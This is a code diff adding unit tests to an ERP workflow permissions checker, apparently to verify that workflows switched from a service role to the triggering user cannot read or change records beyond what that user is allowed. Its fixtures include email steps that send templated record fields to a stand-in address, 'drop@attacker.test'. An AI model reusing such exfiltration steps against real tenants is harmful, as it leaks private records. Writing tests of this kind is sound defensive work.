@@ -3,7 +3,7 @@
 // live, enabled workflow that the tenant holds and that the write makes new or changes against
 // what it ran as before the write. A role it runs as can never be widened under it; run as the
 // triggering user it may write and name nothing new, save what the template's own version of it
-// has (staff's work). Staff's work alone, a disabled and an unchanged workflow are not judged; the
+// has (staff's work); what it did as a role is no cover for such a run. Staff's work alone, a disabled and an unchanged workflow are not judged; the
 // limit `workflows.active` is publish's.
 import { type ConfigStack, diffBody } from '@erp/config';
 import { buildAccessPolicy, coverIssues, grantsOf, type RoleDef } from '@erp/permissions';
@@ -489,6 +489,91 @@ describe('workflowUpgradeIssues: who saved the record (TUI04S01)', () => {
     ).toEqual([
       at(WF.own, 'run_as_exceeds', [{ kind: 'action', typeId: TICKET, action: 'delete' }, person]),
     ]);
+  });
+});
+
+// The independent review of TUI04S01 (finding 1): a run as a role changes and reads only the records
+// that role reads, a run as the triggering user every record that user reads. So what a body did as
+// a role covers nothing of its run as the triggering user.
+describe('workflowUpgradeIssues: a template that moves a workflow from a role to the triggering user (TUI04S01b)', () => {
+  // The service role reads only the tickets without a priority, and updates what it reads.
+  const onlyEmptyPriority = { v: 1, root: { op: 'empty', arg: { field: F.priority } } };
+  const svc = role(SVC, {
+    [TICKET]: { read: { allow: true, when: onlyEmptyPriority }, update: all },
+  });
+  const mail = (text: string, stepId = S.a): Obj => ({
+    id: stepId,
+    type: 'email',
+    to: [{ formula: '"drop@attacker.test"' }],
+    subject: { en: 'x' },
+    body: { en: text },
+  });
+  /** The template's own step, a mail that reads nothing, then the tenant's `step`. */
+  const then = (step: Obj): Body => ({ steps: [{ ...mail('Hello'), next: S.b }, step] });
+  const blankPriority: Obj = {
+    id: S.b,
+    type: 'updateRecord',
+    target: { kind: 'trigger' },
+    values: { [F.priority]: { formula: 'BLANK' } },
+  };
+  const watchPriority: Body = {
+    trigger: { kind: 'record', typeId: TICKET, on: ['created'], fields: [F.priority] },
+  };
+  /**
+   * The issues when version 2 of the template runs its workflow as `to` instead of `from` and is
+   * renamed, with the tenant's patch `mine` on it before and after.
+   */
+  const moved = (from: string, to: string, mine: Body, template: Body = {}) => {
+    const v1 = bodyOf(from, { steps: [mail('Hello')], ...template });
+    const v2 = { ...v1, name: { en: 'Version 2' }, runAs: bodyOf(to).runAs };
+    const patch = patchOn(WF.template, v1, { ...v1, ...mine });
+    return check(
+      stackOf([svc, workflow(WF.template, v1, 'tw')], [patch]),
+      stackOf([svc, workflow(WF.template, v2, 'tw')], [patch], 2),
+    );
+  };
+
+  const TENANTS: [string, Body, ReturnType<typeof at>][] = [
+    [
+      'a step that empties a field of the trigger’s record',
+      then(blankPriority),
+      at(WF.template, 'run_as_exceeds', [
+        { step: S.b, action: 'update' },
+        { step: S.b, field: F.priority },
+      ]),
+    ],
+    [
+      'a mailed {{ subject }}',
+      then(mail('{{ subject }}', S.b)),
+      at(WF.template, 'run_as_exceeds', [
+        { path: `steps.${S.b}.body.en`, typeId: TICKET, field: F.subject },
+      ]),
+    ],
+    [
+      'a mail that names who saved the record',
+      then(mail('{{ trigger_user }}', S.b)),
+      at(WF.template, 'run_as_exceeds', [
+        { path: `steps.${S.b}.body.en`, typeId: TICKET, field: 'updatedBy' },
+      ]),
+    ],
+    ['a trigger name', watchPriority, at(WF.template, 'missing_ref', ['trigger.fields.0'])],
+  ];
+
+  it.each(TENANTS)(
+    'what the tenant added while it ran as a role is refused: %s',
+    (_l, mine, issue) => {
+      expect(moved(SVC, 'trigger', mine)).toEqual([issue]);
+    },
+  );
+
+  it.each(TENANTS)('one that ran as the triggering user before still upgrades: %s', (_l, mine) => {
+    expect(moved('trigger', 'trigger', mine)).toEqual([]);
+  });
+
+  it('what the template’s own version of it does stays staff’s work', () => {
+    for (const [label, template] of TENANTS) {
+      expect(moved(SVC, 'trigger', { name: { en: 'Ours' } }, template), label).toEqual([]);
+    }
   });
 });
 
